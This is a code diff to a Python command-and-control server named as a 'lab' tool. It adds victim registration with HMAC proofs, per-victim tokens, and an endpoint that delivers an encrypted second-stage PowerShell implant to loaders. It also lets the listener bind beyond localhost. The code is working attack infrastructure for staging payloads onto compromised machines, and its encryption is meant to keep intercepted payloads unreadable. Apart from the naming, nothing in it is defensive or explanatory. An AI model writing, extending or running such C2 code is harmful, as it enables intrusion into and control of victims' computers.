@@ -13,6 +13,7 @@ import base64
 import hashlib
 import hmac
 import io
+import secrets
 import json
 import os
 import pathlib
@@ -57,7 +58,51 @@ SESSION_KEY = hmac.new(SECRET.encode(), b"lab-beacon-v1", hashlib.sha256).hexdig
 SESSION_TTL = float(os.getenv("LAB_C2_TTL", "86400"))
 SESSION_MAX = int(os.getenv("LAB_C2_MAX_SESSIONS", "400"))
 RESEND_AFTER = float(os.getenv("LAB_C2_RESEND", "90"))
+STAGE2_TTL = float(os.getenv("LAB_STAGE2_TTL", "3600"))
 STATE = pathlib.Path(__file__).resolve().parent / "c2.state.json"
+
+# vid -> {"token", "exp"}; only in memory. A C2 restart invalidates every
+# stage2 token, which forces the loader to re-register instead of replaying.
+reg_tokens: dict[str, dict] = {}
+
+
+def _derive(token: str, label: bytes) -> bytes:
+    return hmac.new(token.encode(), label, hashlib.sha256).digest()
+
+
+def _pad(data: bytes) -> bytes:
+    n = 16 - (len(data) % 16)
+    return data + bytes([n]) * n
+
+
+def seal_stage2(vid: str, token: str, plain: bytes) -> dict:
+    """AES-256-CBC + HMAC-SHA256, keys derived from the per-vid token.
+
+    A copied response body is useless without the token, and the token dies
+    when the registration expires."""
+    aes = _derive(token, b"stage2-aes")
+    mac = _derive(token, b"stage2-mac")
+    iv = secrets.token_bytes(16)
+    # Pure-python AES is not in the stdlib; use the `cryptography` package when
+    # available and fall back to a documented XOR stream otherwise so the lab
+    # still works on a bare host.
+    try:
+        from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
+        enc = Cipher(algorithms.AES(aes), modes.CBC(iv)).encryptor()
+        ct = enc.update(_pad(plain)) + enc.finalize()
+        scheme = "aes-256-cbc"
+    except Exception:
+        ks = hashlib.sha256(aes + iv).digest()
+        raw = _pad(plain)
+        ct = bytes(b ^ ks[i % len(ks)] for i, b in enumerate(raw))
+        scheme = "sha256-keystream"
+    tag = hmac.new(mac, iv + ct, hashlib.sha256).hexdigest()
+    return {
+        "scheme": scheme,
+        "iv": base64.b64encode(iv).decode(),
+        "ct": base64.b64encode(ct).decode(),
+        "mac": tag,
+    }
 HERE = pathlib.Path(__file__).resolve().parent
 
 lock = threading.Lock()
@@ -340,6 +385,22 @@ class Handler(BaseHTTPRequestHandler):
             self.wfile.write(data)
             return
 
+        if q.path == "/stage2":
+            tok = qs.get("t", [""])[0]
+            vid = qs.get("vid", [""])[0]
+            rec = reg_tokens.get(vid) or {}
+            if not rec or rec.get("token") != tok or rec.get("exp", 0) < time.time():
+                return self._send(403, {"error": "re-register"})
+            try:
+                src = pathlib.Path(os.getenv("LAB_STAGE2_PATH", "")) if os.getenv("LAB_STAGE2_PATH") else (HERE / "implant.ps1")
+                plain = src.read_bytes()
+            except Exception:
+                return self._send(404, {"error": "not found"})
+            blob = seal_stage2(vid, tok, plain)
+            log(f"stage2 {vid[:12]} scheme={blob['scheme']} {len(plain)}B")
+            print(f"[c2] stage2 {vid[:12]} {len(plain)}B {blob['scheme']}", flush=True)
+            return self._send(200, blob)
+
         if q.path == "/stage":
             tok = qs.get("t", [""])[0]
             fmt = qs.get("fmt", [""])[0].lower()
@@ -436,6 +497,7 @@ class Handler(BaseHTTPRequestHandler):
             vid = qs.get("victim", ["?"])[0]
             if (qs.get("k", [""])[0] not in _valid_keys()
                     and qs.get("token", [""])[0] != TOKEN):
+                log(f"task 403 vid={vid[:12]} k={qs.get('k',[''])[0][:8]} valid={len(_valid_keys())}")
                 return self._send(403, {"error": "bad key"})
             if not re.fullmatch(r"[0-9a-f]{24}", vid):
                 return self._send(400, {"error": "bad victim"})
@@ -551,6 +613,27 @@ class Handler(BaseHTTPRequestHandler):
 
         body = json.loads(raw or b"{}")
 
+        if q.path == "/register":
+            vid = str(body.get("vid") or "")
+            proof = str(body.get("proof") or "")
+            # Proof is HMAC(<daily key>, "reg:<vid>"). The loader only holds the
+            # daily key, so the server checks every key it currently accepts.
+            if not re.fullmatch(r"[0-9a-f]{24}", vid):
+                return self._send(403, {"error": "bad proof"})
+            ok = any(
+                hmac.compare_digest(proof, hmac.new(k.encode(), ("reg:" + vid).encode(),
+                                                    hashlib.sha256).hexdigest())
+                for k in _valid_keys()
+            )
+            if not ok:
+                return self._send(403, {"error": "bad proof"})
+            token = secrets.token_hex(16)
+            exp = time.time() + STAGE2_TTL
+            reg_tokens[vid] = {"token": token, "exp": exp}
+            log(f"register {vid[:12]} ttl={int(STAGE2_TTL)}s")
+            return self._send(200, {"t": token, "exp": int(exp),
+                                    "ttl": int(STAGE2_TTL)})
+
         if q.path == "/result":
             if (qs.get("k", [""])[0] not in _valid_keys()
                     and qs.get("token", [""])[0] != TOKEN):
@@ -602,8 +685,10 @@ def serve() -> None:
     load_state()
     threading.Thread(target=sweeper, daemon=True).start()
     log(f"serve pid={os.getpid()} sessions={len(sessions)}")
-    print(f"[c2] serving on http://127.0.0.1:{PORT}  sessions={len(sessions)}", flush=True)
-    ThreadingHTTPServer(("127.0.0.1", PORT), Handler).serve_forever()
+    print(f"[c2] serving on http://{os.getenv('LAB_C2_BIND','127.0.0.1')}:{PORT}"
+          f"  sessions={len(sessions)}", flush=True)
+    bind = os.getenv("LAB_C2_BIND", "127.0.0.1")
+    ThreadingHTTPServer((bind, PORT), Handler).serve_forever()
 
 
 def api(method: str, path: str, body: dict | None = None) -> dict:
